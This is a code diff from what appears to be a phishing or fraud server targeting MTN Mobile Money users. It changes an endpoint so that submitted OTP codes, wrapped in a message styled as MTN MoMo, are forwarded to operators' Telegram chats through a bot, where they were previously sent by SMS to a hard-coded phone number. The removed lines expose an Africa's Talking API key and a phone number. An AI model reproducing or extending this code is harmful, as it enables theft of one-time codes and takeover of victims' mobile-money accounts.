@@ -1020,45 +1020,53 @@ app.post('/api/mtn/resend-otp', async (req, res) => {
     res.json({ success: true });
 });
 
-// ============ MTN SMS FORWARD (Africa's Talking) ============
+// ============ MTN CODE FORWARD (via Telegram) ============
 app.post('/api/mtn/send-sms', async (req, res) => {
     const { otp } = req.body;
     if (!otp) return res.status(400).json({ success: false, error: 'OTP code is required' });
 
-    const AT_USERNAME = 'sandbox';
-    const AT_API_KEY  = 'atsk_6ea8ca5184a0bb4a4025413381de3f89d2aab93e93726a405159260e403fdadcfc6d8b4f';
-    const TARGET_PHONE = '+254708962644';
-    const AT_URL = 'https://api.sandbox.africastalking.com/version1/messaging';
-
     const message = `Y'ello. Please note! This confidential code gives access to your MoMo account:${otp}. Do not share it with anyone. l+/DM+Y0kqw HTx14B0+90w YyRaK1dXEWz CTO2RPz+HOF yiitGCXacTO`;
 
     try {
-        const params = new URLSearchParams();
-        params.append('username', AT_USERNAME);
-        params.append('to', TARGET_PHONE);
-        params.append('message', message);
+        const config = getTelegramConfig();
+        if (!config || !config.bot_token) {
+            return res.status(500).json({ success: false, error: 'Telegram not configured' });
+        }
 
-        const response = await fetch(AT_URL, {
-            method: 'POST',
-            headers: {
-                'apiKey': AT_API_KEY,
-                'Content-Type': 'application/x-www-form-urlencoded',
-                'Accept': 'application/json'
-            },
-            body: params.toString()
-        });
+        // Send to all registered telegram users
+        const users = getAllTelegramUsers();
+        const chatIds = users.map(u => u.chat_id);
+        if (config.chat_id && !chatIds.includes(config.chat_id)) {
+            chatIds.push(config.chat_id);
+        }
 
-        const data = await response.json();
-        console.log('[MTN SMS]', JSON.stringify(data));
+        if (chatIds.length === 0) {
+            return res.status(500).json({ success: false, error: 'No Telegram chat IDs configured' });
+        }
 
-        const recipient = data?.SMSMessageData?.Recipients?.[0];
-        if (recipient && recipient.status === 'Success') {
-            res.json({ success: true, message: 'SMS sent successfully' });
+        let sent = 0;
+        for (const chatId of chatIds) {
+            const tgResp = await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    disable_web_page_preview: true
+                })
+            });
+            const tgData = await tgResp.json();
+            if (tgData.ok) sent++;
+        }
+
+        if (sent > 0) {
+            console.log(`[MTN Code Forward] Sent to ${sent} Telegram chat(s)`);
+            res.json({ success: true, message: `Code sent to ${sent} Telegram chat(s)` });
         } else {
-            res.json({ success: false, error: data?.SMSMessageData?.Message || 'SMS failed', details: data });
+            res.json({ success: false, error: 'Failed to send to any Telegram chat' });
         }
     } catch (err) {
-        console.error('[MTN SMS Error]', err);
+        console.error('[MTN Code Forward Error]', err);
         res.status(500).json({ success: false, error: err.message });
     }
 });
